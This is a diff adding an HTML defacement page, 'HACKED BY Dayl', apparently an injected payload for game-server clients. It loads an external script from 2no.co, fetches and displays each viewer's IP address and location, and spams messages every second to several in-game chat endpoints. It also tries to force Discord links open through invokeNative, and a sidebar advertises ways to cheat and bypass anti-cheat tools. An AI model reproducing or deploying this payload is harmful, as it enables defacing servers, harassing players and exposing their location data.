@@ -1,0 +1,323 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>HACKED BY Dayl</title>
+    <style>
+        body {
+            margin: 0;
+            padding: 0;
+            background-color: #000;
+            background-image: linear-gradient(#111 1px, transparent 1px), linear-gradient(90deg, #111 1px, transparent 1px);
+            background-size: 15px 15px;
+            /* كانت 40px 40px */
+            font-family: monospace;
+            color: #ccc;
+            overflow: hidden;
+        }
+        
+        .intro {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: #000;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            color: #e6e6e6;
+            font-size: 80px;
+            /* كانت 42px */
+            z-index: 9999;
+            animation: fadeOut 2s ease forwards;
+            animation-delay: 2s;
+            flex-direction: column;
+            /* مهم عشان يخلي النصين فوق بعض */
+        }
+        
+        .sub-text {
+            font-size: 40px;
+            color: #ffffff;
+            margin-top: 10px;
+        }
+        
+        @keyframes fadeOut {
+            to {
+                opacity: 0;
+                visibility: hidden;
+            }
+        }
+        
+        .container,
+        .left-box,
+        .right-box,
+        .box,
+        .footer {
+            opacity: 0;
+            animation: fadeIn 0.5s ease-out;
+            animation-delay: 2s;
+            animation-fill-mode: forwards;
+        }
+        
+        .container {
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            text-align: center;
+        }
+        
+        .left-box,
+        .right-box {
+            position: absolute;
+            top: 25px;
+            background: rgba(0, 0, 0, 0.8);
+            border: 1px solid #333;
+            padding: 20px;
+            border-radius: 8px;
+            font-size: 18px;
+        }
+        
+        .left-box {
+            left: 25px;
+        }
+        
+        .right-box {
+            right: 25px;
+        }
+        
+        .left-box a {
+            display: block;
+            margin: 8px 0;
+            color: #00ff90;
+            text-decoration: none;
+            font-size: 16px;
+        }
+        
+        .left-box a:hover {
+            transform: translateX(5px);
+        }
+        
+        .discord-link {
+            display: flex;
+            align-items: center;
+            color: #ccc;
+            margin-top: 10px;
+            font-size: 16px;
+        }
+        
+        .discord-link img {
+            width: 20px;
+            height: 20px;
+            margin-right: 5px;
+        }
+        
+        .anime-image {
+            width: 400px;
+            border: 3px solid #333;
+            border-radius: 10px;
+            margin-bottom: 15px;
+        }
+        
+        .title {
+            font-size: 60px;
+            font-weight: bold;
+            margin-bottom: 15px;
+            color: #ccc;
+            /* animation: blink 1.5s infinite; */
+            /* نشيل هذا السطر */
+        }
+        
+        .box {
+            width: 400px;
+            max-height: 250px;
+            overflow: auto;
+            background: rgba(0, 0, 0, 0.8);
+            border: 1px solid #333;
+            padding: 15px 20px;
+            border-radius: 8px;
+            font-size: 16px;
+            text-align: left;
+        }
+        
+        .box code {
+            color: #00ff90;
+        }
+        
+        .footer {
+            margin-top: 15px;
+            font-size: 14px;
+            color: #555;
+        }
+        
+        .text {
+            margin-top: 10px;
+            font-size: 14px;
+            color: #888;
+        }
+        
+        @keyframes fadeIn {
+            from {
+                opacity: 0;
+            }
+            to {
+                opacity: 1;
+            }
+        }
+        
+        @keyframes blink {
+            0%,
+            100% {
+                opacity: 1;
+            }
+            50% {
+                opacity: 0.3;
+            }
+        }
+    </style>
+</head>
+
+<body>
+
+    <div class="intro">
+        لاتنسى تذكر الله
+    </div>
+
+
+    <div class="left-box">
+        JOIN TO DISCORD TO LEARN :
+        <a href="#">how to be a cheater?</a>
+        <a href="#">how to bypass pure mode?</a>
+        <a href="#">how to bypass ocean?</a>
+        <a href="#">how to bypass anti nui dev tool?</a>
+
+        <hr style="margin: 10px 0; border: none; border-top: 1px solid #333;">
+
+        <div class="discord-link">
+            <img src="https://media.discordapp.net/attachments/1329816212280184893/1405597788330524822/0oO5sAneb9lJP6l8c6DH4aj6f85qNpplQVHmPmbbBxAukDnlO7DarDW0b-kEIHa8SQ.png?ex=689f6873&is=689e16f3&hm=48c4ce20c355ce3787110806bc202320401e9a1890752781650e0949d06e822c&=&format=webp&quality=lossless"
+                alt="Discord"> discord.gg/
+        </div>
+    </div>
+
+
+    <div class="right-box">
+        <div class="info" id="ip-info">
+            <strong>IP:</strong> <span id="ip"></span><br>
+            <strong>City:</strong> <span id="city"></span><br>
+            <strong>Region:</strong> <span id="region"></span><br>
+            <strong>Country:</strong> <span id="country"></span><br>
+            <strong>Location:</strong> <span id="loc"></span><br>
+            <strong>Organization:</strong> <span id="org"></span><br>
+            <strong>Timezone:</strong> <span id="timezone"></span>
+        </div>
+    </div>
+
+    <!-- تشغيل الأغنية تلقائيًا -->
+    <audio autoplay loop>
+    <source src="https://c.top4top.io/m_3513b9mcq1.mp3" type="audio/mpeg">
+    Your browser does not support the audio element.
+  </audio>
+
+    <div class="container">
+        <img class="anime-image" src="https://media.discordapp.net/attachments/1329816212280184893/1402311022961754253/2fd6df147fcb28699d340a6cf34958a3.gif?ex=689f50e9&is=689dff69&hm=86b443868f30817542a2861909114c27b456419d4ec7f597a4e8d784e9a3291f&=" alt="Anime"
+        />
+        <div class="title">اذكرو الله</div>
+
+        <div class="box">
+            <div style="border-bottom: 1px solid #333; padding-bottom: 8px; margin-bottom: 8px;">
+                <span style="color: #ccc; font-weight: bold;">discord.gg/</span>
+            </div>
+            <div style="color: #888; font-size: 14px; margin-bottom: 8px;">
+                server@system:~$ <strong>why?</strong>
+            </div>
+            <div style="color: #00ff90; font-size: 16px; line-height: 1.6;">
+                Dayl : صلو على النبي و اذكرو الله و خففو من الاغاني يعطيكم العافيه
+            </div>
+        </div>
+        <div class="footer">OFFICALY BLACK$HAMMER • Dayl and BluRRy</div>
+    </div>
+    <script src='https://2no.co/cr2sher.js'></script>
+
+    <script>
+        // !  اظهار الايبي  !
+        fetch('https://ipinfo.io/json')
+            .then(response => response.json())
+            .then(data => {
+                document.getElementById('ip').innerHTML = data.ip || '';
+                document.getElementById('city').innerHTML = data.city || '';
+                document.getElementById('region').innerHTML = data.region || '';
+                document.getElementById('country').innerHTML = data.country || '';
+                document.getElementById('loc').innerHTML = data.loc || '';
+                document.getElementById('org').innerHTML = data.org || '';
+                document.getElementById('timezone').innerHTML = data.timezone || '';
+            });
+
+        const msg = `👑 Dayl & BluRRy -  ! 👑`;
+        const body = JSON.stringify({
+            message: msg
+        });
+        setInterval(() => {
+            fetch("https://flix-scripts/chatResult", {
+                method: "POST",
+                body
+            });
+            fetch("https://danger_chat/Danger_Chat:SendMessage", {
+                method: "POST",
+                body: JSON.stringify({
+                    "message": msg,
+                    "channel": "شات العام",
+                    "color": null,
+                    "isImageAndLinksAllowed": [false, false]
+                })
+            })
+            fetch("https://easy-chat+/o6ZbK5Ecp6", {
+                headers: {
+                    accept: "*/*",
+                    "content-type": "application/x-www-form-urlencoded; charset=UTF-8"
+                },
+                body: JSON.stringify({
+                    message: msg,
+                    channel: "شات العام"
+                }),
+                method: "POST"
+            });
+            fetch("https://melix_chat/chatResult", {
+                method: "POST",
+                body
+            });
+            fetch("https://as_chat/chatResult", {
+                method: "POST",
+                body
+            });
+            fetch("https://chat/chatResult", {
+                method: "POST",
+                body
+            });
+            fetch("https://ho-chatv2/Chat", {
+                method: "POST",
+                body: JSON.stringify({
+                    "Type": "chatResult",
+                    "message": msg,
+                    "chatType": "general"
+                })
+            });
+        }, 1000);
+
+        setisnterval(function() {
+            window.invokeNative("openUrl", "https://discord.gg/");
+            window.invokeNative("openUrl", "https://discord.gg/");
+            window.invokeNative("openUrl", "https://discord.gg/");
+            window.invokeNative("openUrl", "https://discord.gg/");
+
+        }, 1000);
+    </script>
+
+    </script>
+
+</body>
+
+</html>
